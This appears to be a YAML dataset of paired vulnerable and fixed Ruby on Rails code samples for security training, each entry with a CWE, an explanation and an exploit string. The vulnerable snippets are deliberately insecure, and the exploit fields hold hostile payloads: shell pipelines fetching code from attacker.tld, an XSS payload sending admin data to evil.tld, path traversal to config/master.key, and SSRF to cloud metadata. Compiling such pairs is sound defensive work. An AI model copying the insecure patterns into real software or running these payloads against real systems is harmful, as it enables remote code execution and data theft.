@@ -1,0 +1,360 @@
+# Curated vulnerable / fixed pairs - Ruby (Ruby on Rails, Sinatra).
+# `# VULN` marks the vulnerable line(s); markers are stripped before the code is used anywhere.
+
+- id: rb-where-interpolation
+  language: ruby
+  framework: rails
+  cwe: CWE-89
+  severity: critical
+  title: ActiveRecord where() with string interpolation
+  vulnerable: |
+    class UsersController < ApplicationController
+      def index
+        @users = User.where("name LIKE '%#{params[:q]}%'") # VULN
+      end
+    end
+  fixed: |
+    class UsersController < ApplicationController
+      def index
+        @users = User.where("name LIKE ?", "%#{User.sanitize_sql_like(params[:q].to_s)}%")
+      end
+    end
+  explanation: >-
+    Interpolating params into a SQL fragment bypasses ActiveRecord's quoting; a quote in q injects SQL.
+  exploit: >-
+    /users?q=%') OR 1=1 OR ('%'='
+  fix: >-
+    Use placeholders (where("name LIKE ?", value)) or hash conditions.
+
+- id: rb-order-arel-sql
+  language: ruby
+  framework: rails
+  cwe: CWE-89
+  severity: high
+  title: Sort parameter wrapped in Arel.sql to silence the raw-SQL guard
+  vulnerable: |
+    def index
+      @products = Product.order(Arel.sql("#{params[:sort]} #{params[:direction]}")) # VULN
+    end
+  fixed: |
+    SORTABLE = %w[name price created_at].freeze
+
+    def index
+      column = SORTABLE.include?(params[:sort]) ? params[:sort] : "created_at"
+      direction = params[:direction] == "asc" ? :asc : :desc
+      @products = Product.order(column => direction)
+    end
+  explanation: >-
+    Arel.sql marks the string as trusted SQL, so the sort parameter injects arbitrary expressions
+    (boolean / time-based extraction).
+  exploit: >-
+    ?sort=(CASE WHEN (SELECT 1 FROM users WHERE admin AND password_digest LIKE '$2a%') THEN name ELSE price END)
+  fix: >-
+    Allow-list sortable columns and pass a hash to order.
+
+- id: rb-system-interpolation
+  language: ruby
+  framework: rails
+  cwe: CWE-78
+  severity: critical
+  title: system() with an interpolated file name
+  vulnerable: |
+    def convert
+      file = params[:file]
+      system("convert uploads/#{file} -resize 300x300 thumbs/#{file}") # VULN
+      head :ok
+    end
+  fixed: |
+    def convert
+      file = File.basename(params[:file].to_s)
+      return head(:bad_request) unless file.match?(/\A[\w-]{1,64}\.(png|jpe?g)\z/i)
+      system("convert", "uploads/#{file}", "-resize", "300x300", "thumbs/#{file}")
+      head :ok
+    end
+  explanation: >-
+    A single string argument is run by /bin/sh, so ; or $( ) in file executes commands.
+  exploit: >-
+    file=a.png;curl attacker.tld/s|sh
+  fix: >-
+    Use the multi-argument form of system (no shell) and validate the file name.
+
+- id: rb-kernel-open-url
+  language: ruby
+  framework: rails
+  cwe: CWE-78
+  severity: critical
+  title: Kernel#open called with a URL parameter
+  vulnerable: |
+    def import
+      data = open(params[:url]).read # VULN
+      Importer.new(data).run
+      head :accepted
+    end
+  fixed: |
+    ALLOWED_IMPORT_HOSTS = %w[data.partner.example.com].freeze
+
+    def import
+      uri = URI.parse(params[:url].to_s)
+      return head(:bad_request) unless uri.is_a?(URI::HTTPS) && ALLOWED_IMPORT_HOSTS.include?(uri.host)
+      Importer.new(Net::HTTP.get(uri)).run
+      head :accepted
+    end
+  explanation: >-
+    Kernel#open executes a command when the argument starts with a pipe, and otherwise opens any local
+    file or (with open-uri) any URL.
+  exploit: >-
+    ?url=|curl attacker.tld/x.sh | sh
+  fix: >-
+    Never pass input to Kernel#open; parse the URI, allow-list the host and use Net::HTTP.
+
+- id: rb-marshal-cookie
+  language: ruby
+  framework: rails
+  cwe: CWE-502
+  severity: critical
+  title: Marshal.load of a base64 cookie
+  vulnerable: |
+    def show
+      prefs = Marshal.load(Base64.decode64(cookies[:prefs].to_s)) # VULN
+      @theme = prefs[:theme]
+    end
+  fixed: |
+    def show
+      prefs = cookies.signed[:prefs].is_a?(Hash) ? cookies.signed[:prefs] : {}
+      @theme = %w[light dark].include?(prefs["theme"]) ? prefs["theme"] : "light"
+    end
+  explanation: >-
+    Marshal.load rebuilds arbitrary Ruby objects; known gadget chains turn this into remote code execution.
+  exploit: >-
+    Cookie prefs=base64(Marshal.dump(universal_gadget_chain("id")))
+  fix: >-
+    Store JSON in signed/encrypted cookies and validate values; never Marshal.load untrusted data.
+
+- id: rb-yaml-unsafe-load
+  language: ruby
+  framework: rails
+  cwe: CWE-502
+  severity: critical
+  title: YAML.unsafe_load on an uploaded settings file
+  vulnerable: |
+    def import_settings
+      settings = YAML.unsafe_load(params[:settings_file].read) # VULN
+      current_user.update!(settings: settings)
+    end
+  fixed: |
+    def import_settings
+      settings = YAML.safe_load(params[:settings_file].read, permitted_classes: [], aliases: false)
+      return head(:bad_request) unless settings.is_a?(Hash)
+      current_user.update!(settings: settings.slice("theme", "locale", "timezone"))
+    end
+  explanation: >-
+    unsafe_load can instantiate arbitrary classes (!ruby/object tags), which leads to code execution
+    through deserialization gadgets.
+  exploit: >-
+    Upload YAML with a !ruby/object:Gem::Installer ... gadget chain
+  fix: >-
+    Use YAML.safe_load with no permitted classes and validate the keys.
+
+- id: rb-send-file-traversal
+  language: ruby
+  framework: rails
+  cwe: CWE-22
+  severity: high
+  title: send_file with a joined params filename
+  vulnerable: |
+    def download
+      send_file Rails.root.join("storage", "exports", params[:filename]) # VULN
+    end
+  fixed: |
+    def download
+      export = current_user.exports.find(params[:id])
+      send_file Rails.root.join("storage", "exports", File.basename(export.file_name))
+    end
+  explanation: >-
+    Pathname#join resolves ../ and absolute paths, so any file readable by the app (config/master.key,
+    /etc/passwd) can be downloaded.
+  exploit: >-
+    /exports/download?filename=../../config/master.key
+  fix: >-
+    Look the file up through a database record owned by the user and use File.basename.
+
+- id: rb-html-safe-helper
+  language: ruby
+  framework: rails
+  cwe: CWE-79
+  severity: medium
+  title: Comment body interpolated into a string marked html_safe
+  vulnerable: |
+    def render_comment(comment)
+      "<p class=\"comment\">#{comment.body}</p>".html_safe # VULN
+    end
+  fixed: |
+    def render_comment(comment)
+      content_tag(:p, comment.body, class: "comment")
+    end
+  explanation: >-
+    html_safe disables Rails' automatic escaping for the whole string, including the user-controlled
+    comment body (stored XSS).
+  exploit: >-
+    Post a comment with body <script>fetch('/admin/users.json').then(r=>r.text()).then(t=>fetch('//evil.tld',{method:'POST',body:t}))</script>
+  fix: >-
+    Build markup with content_tag / tag helpers or ERB, which escape interpolated values.
+
+- id: rb-erb-template-injection
+  language: ruby
+  framework: rails
+  cwe: CWE-1336
+  severity: critical
+  title: ERB template compiled from a request parameter
+  vulnerable: |
+    def preview
+      template = ERB.new(params[:template]) # VULN
+      render html: template.result(binding).html_safe
+    end
+  fixed: |
+    def preview
+      template = Liquid::Template.parse(params[:template].to_s)
+      render html: template.render("user" => { "name" => current_user.name })
+    end
+  explanation: >-
+    ERB executes embedded Ruby, so the template parameter is arbitrary code execution on the server.
+  exploit: >-
+    template=<%= `id` %>
+  fix: >-
+    Use a sandboxed template language (Liquid) for user-authored templates.
+
+- id: rb-permit-bang
+  language: ruby
+  framework: rails
+  cwe: CWE-915
+  severity: high
+  title: Strong parameters bypassed with permit!
+  vulnerable: |
+    def update
+      @user = current_user
+      @user.update(params.require(:user).permit!) # VULN
+      redirect_to profile_path
+    end
+  fixed: |
+    def update
+      @user = current_user
+      @user.update(params.require(:user).permit(:name, :email, :bio))
+      redirect_to profile_path
+    end
+  explanation: >-
+    permit! allows every attribute, so users can set admin, role or confirmed_at.
+  exploit: >-
+    PATCH /profile user[admin]=true
+  fix: >-
+    Permit only the attributes users are allowed to change.
+
+- id: rb-redirect-allow-other-host
+  language: ruby
+  framework: rails
+  cwe: CWE-601
+  severity: medium
+  title: redirect_to params with allow_other_host
+  vulnerable: |
+    def create
+      user = User.authenticate_by(email: params[:email], password: params[:password])
+      return render(:new, status: :unauthorized) unless user
+      session[:user_id] = user.id
+      redirect_to params[:return_to], allow_other_host: true # VULN
+    end
+  fixed: |
+    def create
+      user = User.authenticate_by(email: params[:email], password: params[:password])
+      return render(:new, status: :unauthorized) unless user
+      reset_session
+      session[:user_id] = user.id
+      redirect_to(url_from(params[:return_to]) || root_path)
+    end
+  explanation: >-
+    allow_other_host: true disables Rails' open-redirect protection for a user-controlled target.
+  exploit: >-
+    /login?return_to=https://evil.tld/session-expired
+  fix: >-
+    Use url_from (returns nil for external URLs) or redirect only to known paths.
+
+- id: rb-skip-csrf
+  language: ruby
+  framework: rails
+  cwe: CWE-352
+  severity: high
+  title: CSRF protection skipped for a money-transfer controller
+  vulnerable: |
+    class TransfersController < ApplicationController
+      skip_before_action :verify_authenticity_token # VULN
+
+      def create
+        current_user.transfers.create!(to: params[:to], amount: params[:amount])
+        redirect_to transfers_path
+      end
+    end
+  fixed: |
+    class TransfersController < ApplicationController
+      def create
+        current_user.transfers.create!(to: params[:to], amount: params[:amount])
+        redirect_to transfers_path
+      end
+    end
+  explanation: >-
+    The endpoint uses cookie sessions but does not verify the authenticity token, so any website can
+    submit transfers on behalf of a logged-in victim.
+  exploit: >-
+    <form action="https://bank.example/transfers" method="post"><input name="to" value="attacker"><input name="amount" value="5000"></form> auto-submitted
+  fix: >-
+    Keep protect_from_forgery enabled (and use token auth, not cookies, for API clients).
+
+- id: rb-regex-line-anchors
+  language: ruby
+  framework: ""
+  cwe: CWE-625
+  severity: medium
+  title: URL allow-list regex uses ^ and $ (line anchors)
+  vulnerable: |
+    def valid_callback?(url)
+      url.match?(/^https:\/\/[a-z0-9.-]+\.example\.com\//) # VULN
+    end
+  fixed: |
+    def valid_callback?(url)
+      uri = URI.parse(url)
+      uri.is_a?(URI::HTTPS) && uri.host.end_with?(".example.com")
+    rescue URI::InvalidURIError
+      false
+    end
+  explanation: >-
+    In Ruby ^ and $ match at line boundaries, so a value with a newline passes the check even though its
+    first line points somewhere else (validation bypass leading to SSRF).
+  exploit: >-
+    "http://169.254.169.254/latest/meta-data\nhttps://x.example.com/"
+  fix: >-
+    Use \A and \z anchors, or better parse the URL and check the host.
+
+- id: rb-constantize-param
+  language: ruby
+  framework: rails
+  cwe: CWE-470
+  severity: high
+  title: Class name from params passed to constantize
+  vulnerable: |
+    def create
+      klass = params[:type].constantize # VULN
+      @report = klass.new(params[:options])
+      @report.generate
+    end
+  fixed: |
+    REPORTS = { "sales" => SalesReport, "inventory" => InventoryReport }.freeze
+
+    def create
+      klass = REPORTS.fetch(params[:type]) { return head(:bad_request) }
+      @report = klass.new(params.require(:options).permit(:from, :to))
+      @report.generate
+    end
+  explanation: >-
+    Any loaded class can be instantiated with attacker-controlled arguments (unsafe reflection), which
+    can lead to file access or code execution through dangerous constructors.
+  exploit: >-
+    type=Logger&options=/var/www/app/public/shell.rb   (or another class with side-effecting initializer)
+  fix: >-
+    Map allowed type names to classes with an explicit allow-list hash.
